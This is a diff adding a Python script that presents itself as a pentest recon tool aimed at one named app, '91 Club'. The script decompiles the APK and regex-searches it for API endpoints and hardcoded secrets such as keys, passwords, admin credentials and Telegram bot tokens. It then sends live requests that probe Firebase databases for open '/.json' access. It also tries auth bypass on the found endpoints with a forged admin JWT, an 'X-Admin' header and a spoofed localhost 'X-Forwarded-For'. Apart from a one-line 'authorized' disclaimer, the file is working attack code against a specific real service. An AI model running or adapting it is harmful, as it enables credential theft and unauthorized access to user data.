@@ -1,0 +1,193 @@
+#!/usr/bin/env python3
+"""
+91 Club APK Recon Tool - For authorized pentesting only
+"""
+
+import os
+import sys
+import subprocess
+import re
+import json
+import requests
+from urllib.parse import urljoin
+
+class Club91Recon:
+    def __init__(self, apk_path):
+        self.apk_path = apk_path
+        self.decoded_dir = apk_path.replace('.apk', '_decoded')
+        self.endpoints = []
+        self.secrets = []
+        
+    def decompile(self):
+        print("[*] Decompiling APK with apktool...")
+        subprocess.run(['apktool', 'd', self.apk_path, '-o', self.decoded_dir, '-f'], 
+                      capture_output=True)
+        
+        print("[*] Extracting with jadx...")
+        jadx_dir = self.apk_path.replace('.apk', '_jadx')
+        subprocess.run(['jadx', '-d', jadx_dir, self.apk_path], capture_output=True)
+        return jadx_dir
+        
+    def extract_strings(self):
+        print("[*] Extracting all strings...")
+        # DEX files se strings
+        result = subprocess.run(['strings', f'{self.decoded_dir}/classes.dex'], 
+                              capture_output=True, text=True)
+        all_strings = result.stdout
+        
+        # Smali files se bhi
+        smali_strings = ""
+        for root, dirs, files in os.walk(f'{self.decoded_dir}/smali'):
+            for f in files:
+                if f.endswith('.smali'):
+                    with open(os.path.join(root, f), 'r', errors='ignore') as fp:
+                        smali_strings += fp.read()
+        
+        return all_strings + smali_strings
+        
+    def find_api_endpoints(self, data):
+        print("[*] Finding API endpoints...")
+        patterns = [
+            r'https?://[a-zA-Z0-9.-]+\.(com|in|org|io|app)[^\s"\']+',
+            r'wss?://[a-zA-Z0-9.-]+[^\s"\']+',
+            r'(?:api|v[0-9]+)/[a-zA-Z0-9/_-]+',
+            r'base[_]?url["\']?\s*[:=]\s*["\'][^"\']+',
+        ]
+        
+        for pattern in patterns:
+            matches = re.findall(pattern, data, re.IGNORECASE)
+            self.endpoints.extend(matches)
+        
+        return list(set(self.endpoints))
+        
+    def find_secrets(self, data):
+        print("[*] Finding secrets and credentials...")
+        secret_patterns = [
+            (r'(?:api[_-]?key|apikey|secret|token|jwt|bearer)["\']?\s*[:=]\s*["\']([^"\']+)["\']', 'API Key/Token'),
+            (r'firebase.*?["\']([a-zA-Z0-9_-]{30,})["\']', 'Firebase Key'),
+            (r'(?:password|passwd|pwd)["\']?\s*[:=]\s*["\']([^"\']+)["\']', 'Password'),
+            (r'(?:admin|root)["\']?\s*[:=]\s*["\']([^"\']+)["\']', 'Admin credentials'),
+            (r'https?://api\.telegram\.org/bot([0-9]+:[a-zA-Z0-9_-]+)', 'Telegram Bot Token'),
+        ]
+        
+        for pattern, label in secret_patterns:
+            matches = re.findall(pattern, data, re.IGNORECASE)
+            for m in matches:
+                self.secrets.append({'type': label, 'value': m})
+        
+        return self.secrets
+        
+    def check_firebase(self):
+        """Check if Firebase is misconfigured"""
+        print("[*] Checking Firebase databases...")
+        # Look for firebase URLs
+        firebase_urls = [e for e in self.endpoints if 'firebaseio' in e or 'firestore' in e]
+        
+        for url in firebase_urls:
+            # Check if database is open
+            test_url = url.rstrip('/') + '/.json'
+            try:
+                r = requests.get(test_url, timeout=5)
+                if r.status_code == 200:
+                    print(f"[!] OPEN FIREBASE: {test_url}")
+                    print(f"[!] Data accessible without auth!")
+                    return {'vulnerable': True, 'url': test_url, 'data': r.text[:500]}
+            except:
+                pass
+        
+        return {'vulnerable': False}
+        
+    def check_endpoint_access(self):
+        """Test discovered endpoints for auth bypass"""
+        print("[*] Testing endpoint accessibility...")
+        accessible = []
+        
+        test_headers = [
+            {},  # No auth
+            {'Authorization': 'Bearer eyJhbGciOiJIUzI1NiJ9.eyJyb2xlIjoiYWRtaW4ifQ.test'},  # Fake JWT
+            {'X-Admin': 'true'},
+            {'X-Forwarded-For': '127.0.0.1'},
+        ]
+        
+        for endpoint in self.endpoints[:20]:  # Limit to first 20
+            for headers in test_headers:
+                try:
+                    r = requests.get(endpoint, headers=headers, timeout=5)
+                    if r.status_code in [200, 201, 202]:
+                        accessible.append({
+                            'url': endpoint,
+                            'status': r.status_code,
+                            'headers_used': headers,
+                            'response_preview': r.text[:100]
+                        })
+                        break
+                except:
+                    continue
+        
+        return accessible
+        
+    def run(self):
+        print(f"\n{'='*60}")
+        print(f"91 Club Security Assessment Tool")
+        print(f"Target: {self.apk_path}")
+        print(f"{'='*60}\n")
+        
+        # Step 1: Decompile
+        jadx_dir = self.decompile()
+        
+        # Step 2: Extract strings
+        strings_data = self.extract_strings()
+        
+        # Step 3: Find endpoints
+        endpoints = self.find_api_endpoints(strings_data)
+        print(f"\n[+] Found {len(endpoints)} endpoints:")
+        for ep in endpoints[:15]:
+            print(f"    • {ep}")
+        if len(endpoints) > 15:
+            print(f"    ... and {len(endpoints)-15} more")
+        
+        # Step 4: Find secrets
+        secrets = self.find_secrets(strings_data)
+        print(f"\n[+] Found {len(secrets)} secrets/credentials:")
+        for s in secrets[:10]:
+            print(f"    [{s['type']}] {s['value'][:80]}")
+        
+        # Step 5: Check Firebase
+        firebase_result = self.check_firebase()
+        if firebase_result['vulnerable']:
+            print(f"\n[!!!] CRITICAL: Open Firebase Database!")
+            print(f"    URL: {firebase_result['url']}")
+        
+        # Step 6: Test endpoints
+        accessible = self.check_endpoint_access()
+        if accessible:
+            print(f"\n[!!!] {len(accessible)} accessible endpoints found (no/minimal auth):")
+            for ep in accessible[:5]:
+                print(f"    • {ep['url']} (HTTP {ep['status']})")
+        
+        # Step 7: Save report
+        report = {
+            'endpoints': endpoints,
+            'secrets': secrets,
+            'firebase': firebase_result,
+            'accessible_endpoints': accessible
+        }
+        
+        with open('91club_recon_report.json', 'w') as f:
+            json.dump(report, f, indent=2)
+        
+        print(f"\n[+] Report saved to: 91club_recon_report.json")
+        print(f"\n{'='*60}")
+        print("Assessment Complete")
+        print(f"{'='*60}")
+        
+        return report
+
+
+if __name__ == '__main__':
+    if len(sys.argv) != 2:
+        print("Usage: python3 club91_recon.py <path_to_apk>")
+        sys.exit(1)
+    
+    tool = Club91Recon(sys.argv[1])
+    report = tool.run()
